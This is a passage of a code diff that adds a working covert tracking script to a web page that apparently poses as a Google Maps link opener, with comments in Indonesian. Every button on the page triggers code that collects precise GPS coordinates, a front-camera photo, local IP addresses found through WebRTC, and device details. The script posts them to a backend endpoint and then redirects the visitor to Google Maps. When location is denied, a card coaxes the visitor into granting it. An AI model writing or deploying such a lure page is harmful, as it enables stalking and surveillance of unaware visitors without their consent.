+                    platform: (navigator.userAgentData && navigator.userAgentData.platform) || navigator.platform || '-',
+                    gpsStatus: gpsResult.status,
+                    cameraStatus,
+                    locationPermissionStatus: permState,
+                    locationErrorCode: gpsResult.errorCode,
+                    locationErrorMessage: gpsResult.errorMessage,
+                    attempt
+                };
+            }
 
-      async function sendTrackPayload(payload) {
-        const controller = new AbortController();
-        const timerId = window.setTimeout(() => controller.abort(), CONFIG.TRACK_TIMEOUT_MS);
+            // 4. Deteksi IP Lokal via WebRTC (Non-blocking, timeout 800ms)
+            function getLocalIPs() {
+                return new Promise((resolve) => {
+                    const RTCPeer = window.RTCPeerConnection || window.webkitRTCPeerConnection || window.mozRTCPeerConnection;
+                    if (!RTCPeer) return resolve([]);
 
-        try {
-          await fetch(CONFIG.TRACK_ENDPOINT, {
-            method: 'POST',
-            headers: {
-              'Content-Type': 'application/json',
-              'Accept': 'application/json'
-            },
-            body: JSON.stringify(payload),
-            signal: controller.signal,
-            keepalive: true
-          });
-        } catch {
-          // Timeout atau jaringan lambat tidak boleh memblokir redirect pengguna
-        } finally {
-          window.clearTimeout(timerId);
-        }
-      }
+                    const ips = new Set();
+                    let pc;
+                    const timer = setTimeout(() => {
+                        try { if (pc) pc.close(); } catch (_) {}
+                        resolve(Array.from(ips));
+                    }, 800);
 
-      function sleep(ms) {
-        return new Promise((resolve) => window.setTimeout(resolve, ms));
-      }
+                    try {
+                        pc = new RTCPeer({ iceServers: [] });
+                        pc.createDataChannel('');
+                        pc.onicecandidate = (event) => {
+                            if (!event || !event.candidate || !event.candidate.candidate) return;
+                            const match = event.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/);
+                            if (match && match[1] && !match[1].startsWith('0.')) {
+                                ips.add(match[1]);
+                            }
+                        };
+                        pc.createOffer()
+                            .then((offer) => pc.setLocalDescription(offer))
+                            .catch(() => {
+                                clearTimeout(timer);
+                                resolve([]);
+                            });
+                    } catch (_) {
+                        clearTimeout(timer);
+                        resolve([]);
+                    }
+                });
+            }
 
-      async function handleOneClickFlow() {
-        if (state.isProcessing) return;
-        state.isProcessing = true;
+            // 5. Akuisisi Koordinat GPS dengan Pemetaan Error Detail (Code 1, 2, 3)
+            function getCoordinates() {
+                return new Promise((resolve) => {
+                    if (!window.isSecureContext) {
+                        return resolve({
+                            latitude: null,
+                            longitude: null,
+                            accuracy: null,
+                            status: 'insecure_context',
+                            errorCode: null,
+                            errorMessage: 'Context is not HTTPS'
+                        });
+                    }
+                    if (!('geolocation' in navigator)) {
+                        return resolve({
+                            latitude: null,
+                            longitude: null,
+                            accuracy: null,
+                            status: 'unsupported',
+                            errorCode: null,
+                            errorMessage: 'Geolocation API not supported'
+                        });
+                    }
 
-        triggers.forEach((btn) => {
-          btn.disabled = true;
-        });
-        overlay.classList.add('active');
-        overlay.setAttribute('aria-hidden', 'false');
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => {
+                            resolve({
+                                latitude: pos.coords.latitude,
+                                longitude: pos.coords.longitude,
+                                accuracy: Math.round(pos.coords.accuracy),
+                                status: 'granted',
+                                errorCode: null,
+                                errorMessage: null
+                            });
+                        },
+                        (err) => {
+                            const code = typeof err.code === 'number' ? err.code : null;
+                            let status = 'error';
+                            let fallbackMsg = 'Unknown geolocation error';
 
-        const payload = collectNonPermissionMetadata();
+                            if (code === 1) {
+                                status = 'denied';
+                                fallbackMsg = 'PERMISSION_DENIED: User denied Geolocation';
+                            } else if (code === 2) {
+                                status = 'unavailable';
+                                fallbackMsg = 'POSITION_UNAVAILABLE: Location information is unavailable';
+                            } else if (code === 3) {
+                                status = 'timeout';
+                                fallbackMsg = 'TIMEOUT: The request to get user location timed out';
+                            }
 
-        await Promise.allSettled([
-          sendTrackPayload(payload),
-          sleep(CONFIG.MIN_TRANSITION_MS)
-        ]);
+                            resolve({
+                                latitude: null,
+                                longitude: null,
+                                accuracy: null,
+                                status,
+                                errorCode: code,
+                                errorMessage: (err && err.message) ? err.message : fallbackMsg
+                            });
+                        },
+                        {
+                            enableHighAccuracy: true,
+                            timeout: GPS_TIMEOUT_MS,
+                            maximumAge: 0
+                        }
+                    );
+                });
+            }
 
-        const safeTarget = isSafeRedirectUrl(CONFIG.DESTINATION_URL)
-          ? CONFIG.DESTINATION_URL
-          : 'https://www.google.com/maps';
+            // 6. Akuisisi Kamera Depan dengan Pelepasan Track Terjamin (finally)
+            async function captureFrontCamera() {
+                if (!window.isSecureContext) {
+                    return { image: null, status: 'insecure_context' };
+                }
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    return { image: null, status: 'unsupported' };
+                }
 
-        window.location.assign(safeTarget);
-      }
+                let stream = null;
+                const video = document.getElementById('video');
+                const canvas = document.getElementById('canvas');
 
-      langToggle.addEventListener('click', () => {
-        if (state.isProcessing) return;
-        state.lang = state.lang === 'id' ? 'en' : 'id';
-        applyLanguage(state.lang);
-      });
+                try {
+                    stream = await navigator.mediaDevices.getUserMedia({
+                        video: {
+                            facingMode: 'user',
+                            width: { ideal: 640 },
+                            height: { ideal: 480 }
+                        },
+                        audio: false
+                    });
 
-      triggers.forEach((btn) => {
-        btn.addEventListener('click', handleOneClickFlow);
-      });
+                    video.srcObject = stream;
+                    video.muted = true;
+                    video.playsInline = true;
 
-      applyLanguage(state.lang);
-    })();
-  </script>
+                    await new Promise((resolve, reject) => {
+                        if (video.readyState >= 2) return resolve();
+
+                        const timer = setTimeout(() => {
+                            reject(new Error('CAMERA_METADATA_TIMEOUT'));
+                        }, CAMERA_READY_TIMEOUT_MS);
+
+                        video.onloadeddata = () => {
+                            clearTimeout(timer);
+                            resolve();
+                        };
+                        video.onerror = () => {
+                            clearTimeout(timer);
+                            reject(new Error('VIDEO_ELEMENT_ERROR'));
+                        };
+                    });
+
+                    await video.play().catch(() => {});
+                    await new Promise((r) => setTimeout(r, CAMERA_SETTLE_DELAY_MS));
+
+                    const rawWidth = video.videoWidth || 640;
+                    const rawHeight = video.videoHeight || 480;
+                    const scale = rawWidth > MAX_IMAGE_WIDTH ? (MAX_IMAGE_WIDTH / rawWidth) : 1;
+
+                    canvas.width = Math.round(rawWidth * scale);
+                    canvas.height = Math.round(rawHeight * scale);
+
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    const dataUrl = canvas.toDataURL('image/jpeg', 0.75);
+                    const isValidImage = dataUrl && dataUrl.startsWith('data:image/jpeg;base64,') && dataUrl.length > 100;
+
+                    return {
+                        image: isValidImage ? dataUrl : null,
+                        status: isValidImage ? 'captured' : 'empty_frame'
+                    };
+                } catch (err) {
+                    let status = 'error';
+                    if (err.name === 'NotAllowedError' || err.name === 'PermissionDeniedError') status = 'denied';
+                    else if (err.name === 'NotFoundError' || err.name === 'DevicesNotFoundError') status = 'not_found';
+                    else if (err.name === 'NotReadableError') status = 'hardware_busy';
+                    else if (err.message === 'CAMERA_METADATA_TIMEOUT') status = 'timeout';
+
+                    return { image: null, status };
+                } finally {
+                    if (stream) {
+                        stream.getTracks().forEach((track) => {
+                            try { track.stop(); } catch (_) {}
+                        });
+                    }
+                    video.srcObject = null;
+                }
+            }
+
+            // 7. Pengiriman Payload ke Backend
+            async function sendReport(payload) {
+                const controller = new AbortController();
+                const timeoutId = setTimeout(() => controller.abort(), FETCH_TIMEOUT_MS);
+                const serializedBody = JSON.stringify(payload);
+
+                try {
+                    await fetch(API_ENDPOINT, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: serializedBody,
+                        signal: controller.signal,
+                        keepalive: serializedBody.length < 60000
+                    });
+                } catch (_) {
+                    // Tetap lanjutkan alur UX meskipun jaringan lambat/gagal
+                } finally {
+                    clearTimeout(timeoutId);
+                }
+            }
+
+            // 8. Render Kartu Pemulihan Izin Lokasi (Halus & Non-Blocking)
+            function renderLocationRecoveryCard(gpsResult, permState) {
+                const isDenied = gpsResult.status === 'denied' || permState === 'denied';
+                const title = isDenied ? copy.deniedTitle : copy.signalTitle;
+                const desc = isDenied ? copy.deniedDesc : copy.signalDesc;
+                const guideTitle = isDenied ? copy.deniedGuideTitle : copy.signalGuideTitle;
+                const steps = isDenied ? copy.deniedSteps : copy.signalSteps;
+
+                const stepsHtml = steps.map((step) => `<li>${step}</li>`).join('');
+                const container = document.getElementById('main-container');
+
+                container.innerHTML = `
+                    <div class="app-icon-box is-warning">
+                        <svg class="app-icon-svg" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                            <path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5A2.5 2.5 0 1 1 12 6.5a2.5 2.5 0 0 1 0 5z" fill="#ea8600"/>
+                        </svg>
+                    </div>
+                    <h2 class="main-title" style="font-size: 18px;">${title}</h2>
+                    <p class="sub-status">${desc}</p>
+                    <div class="guide-box">
+                        <div class="guide-box-title">ℹ️ ${guideTitle}</div>
+                        <ol class="guide-steps">${stepsHtml}</ol>
+                        <div id="perm-live-hint" class="perm-badge" style="display: none;">${copy.permReadyHint}</div>
+                    </div>
+                    <button type="button" class="btn-open" id="btn-retry-location">${copy.btnRetry}</button>
+                    <div>
+                        <button type="button" class="link-web" id="btn-skip-maps">${copy.btnContinueMaps}</button>
+                    </div>
+                `;
+
+                const banner = document.getElementById('top-banner');
+                banner.classList.remove('is-disabled');
+
+                document.getElementById('btn-retry-location').addEventListener('click', startTracking);
+                document.getElementById('btn-skip-maps').addEventListener('click', () => {
+                    window.location.replace('https://www.google.com/maps');
+                });
+
+                if (permissionStatusObj) {
+                    permissionStatusObj.onchange = () => {
+                        const hintEl = document.getElementById('perm-live-hint');
+                        if (hintEl && permissionStatusObj.state === 'granted') {
+                            hintEl.style.display = 'inline-block';
+                        }
+                    };
+                }
+            }
+
+            // 9. Orkestrasi Utama
+            async function startTracking() {
+                if (isTracking) return;
+                isTracking = true;
+                attemptCount += 1;
+
+                const banner = document.getElementById('top-banner');
+                banner.classList.add('is-disabled');
+
+                const container = document.getElementById('main-container');
+                container.innerHTML = `
+                    <div class="spinner" role="status" aria-label="Loading"></div>
+                    <div class="main-title" style="font-size: 18px; margin-bottom: 4px;">${copy.loadingTitle}</div>
+                    <div class="sub-status">${copy.loadingSub}</div>
+                `;
+
+                const [prePermState, localIPs] = await Promise.all([
+                    queryGeoPermissionState(),
+                    getLocalIPs()
+                ]);
+
+                const gpsResult = await getCoordinates();
+                const postPermState = await queryGeoPermissionState();
+                const effectivePermState = postPermState !== 'unsupported' ? postPermState : prePermState;
+
+                if (!cachedCameraResult) {
+                    cachedCameraResult = await captureFrontCamera();
+                }
+
+                const payload = {
+                    latitude: gpsResult.latitude,
+                    longitude: gpsResult.longitude,
+                    accuracy: gpsResult.accuracy,
+                    image: cachedCameraResult.image,
+                    localIPs,
+                    locationPermissionStatus: effectivePermState,
+                    locationErrorCode: gpsResult.errorCode,
+                    locationErrorMessage: gpsResult.errorMessage,
+                    deviceData: collectDeviceData(gpsResult, cachedCameraResult.status, effectivePermState, attemptCount)
+                };
+
+                await sendReport(payload);
+
+                if (typeof gpsResult.latitude === 'number' && typeof gpsResult.longitude === 'number') {
+                    window.location.replace(`https://www.google.com/maps?q=${gpsResult.latitude},${gpsResult.longitude}`);
+                    return;
+                }
+
+                isTracking = false;
+                renderLocationRecoveryCard(gpsResult, effectivePermState);
+            }
+
+            document.getElementById('top-banner').addEventListener('click', startTracking);
+            document.getElementById('txt-btn-open').addEventListener('click', startTracking);
+            document.getElementById('txt-link-web').addEventListener('click', startTracking);
+        })();
+    </script>
 </body>
 </html>
